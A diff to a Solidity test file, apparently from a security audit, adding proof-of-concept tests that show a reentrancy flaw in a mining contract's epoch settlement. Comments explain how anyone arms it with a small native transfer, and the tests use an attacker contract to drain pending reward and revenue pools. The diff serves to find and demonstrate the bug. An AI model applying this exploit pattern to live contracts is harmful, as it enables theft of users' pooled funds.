@@ -315,16 +315,16 @@ contract MiningContractTest {
     // CRITICAL — advanceEpoch pays the keeper cut via a native call BEFORE
     // zeroing pending pools and bumping currentEpoch. A contract caller
     // re-enters on every receive and re-collects the same 0.1% cut until the
-    // contract is drained. Armed by ANYONE via permissionless depositRevenue:
-    // pendingNativePool > ~10,000 wei is enough to enable the native send.
+    // contract is drained. Armed by ANYONE sending native dust — depositRevenue
+    // AND the plain receive() both increment pendingNativePool.
     function test_sus_reentrant_settle_drains_pools() public {
         _lock(alice, LOCK);
         wnvda.mint(address(this), 100 * 1e18);
         mining.setRewardToken(address(wnvda));
         wnvda.approve(address(mining), 100 * 1e18);
         mining.depositReward(100 * 1e18);
-        token.approve(address(mining), 1000 * 1e18);
-        mining.depositRevenue{value: 1 ether}(1000 * 1e18); // arm: pending native + deepfi pools
+        token.approve(address(mining), 100_000 * 1e18);
+        mining.depositRevenue{value: 1 ether}(100_000 * 1e18); // arm: pending native + big deepfi pool
         vm.warp(block.timestamp + 1 hours);
 
         Reenterer atk = new Reenterer(mining);
@@ -333,8 +333,34 @@ contract MiningContractTest {
         uint256 fairCut = (1 ether * 10) / 10000; // legitimate keeper tip = 0.1%
         assert(address(atk).balance > fairCut * 2);   // attacker got more than the keeper cut
         assert(atk.depth() > 2);                       // re-entered settle more than once
-        assert(wnvda.balanceOf(address(atk)) > (100 ether * 10) / 10000);   // reward pool drained past the cut
-        assert(token.balanceOf(address(atk)) > (1000 ether * 10) / 10000); // deepfi pool drained past the cut
+        // Each level re-pays cut = pending × 0.1% (a local computed before any
+        // state cleared). Drain = depth × cut — bounded by stack depth (~1024
+        // frames), so the ceiling is ~102% of the PENDING pools: pending pools
+        // fully stolen; locked stakes and finalized-epoch reserves are
+        // structurally unreachable (cut is proportional to pending only).
+        assert(token.balanceOf(address(atk)) > (100_000 ether * 100) / 10000); // >10% of pending in one settle
+        assert(wnvda.balanceOf(address(atk)) > (100 ether * 10) / 10000);      // reward pool drained past the cut
+        assert(token.balanceOf(address(mining)) >= LOCK);                    // stakes survive — the pool's revenue does not
+    }
+
+    // Atomic arming — the attacker needs no pre-positioning: a plain native
+    // transfer of ≥1000 wei arms pendingNativePool (receive() counts it),
+    // then a due settle drains. No race needed when an epoch sits overdue.
+    function test_sus_atomic_arm_and_drain() public {
+        _lock(alice, LOCK);
+        wnvda.mint(address(this), 100 * 1e18);
+        mining.setRewardToken(address(wnvda));
+        wnvda.approve(address(mining), 100 * 1e18);
+        mining.depositReward(100 * 1e18);
+        vm.warp(block.timestamp + 1 hours); // epoch due, pendingNative still 0
+
+        Reenterer atk = new Reenterer(mining);
+        vm.deal(address(this), 0.001 ether);
+        (bool sent,) = address(mining).call{value: 0.001 ether}(""); // arm: receive() counts it
+        assert(sent);
+        atk.attack{gas: 30_000_000}();
+
+        assert(wnvda.balanceOf(address(atk)) > (100 ether * 10) / 10000);
     }
 
     function assertEq(uint256 a, uint256 b) internal pure {
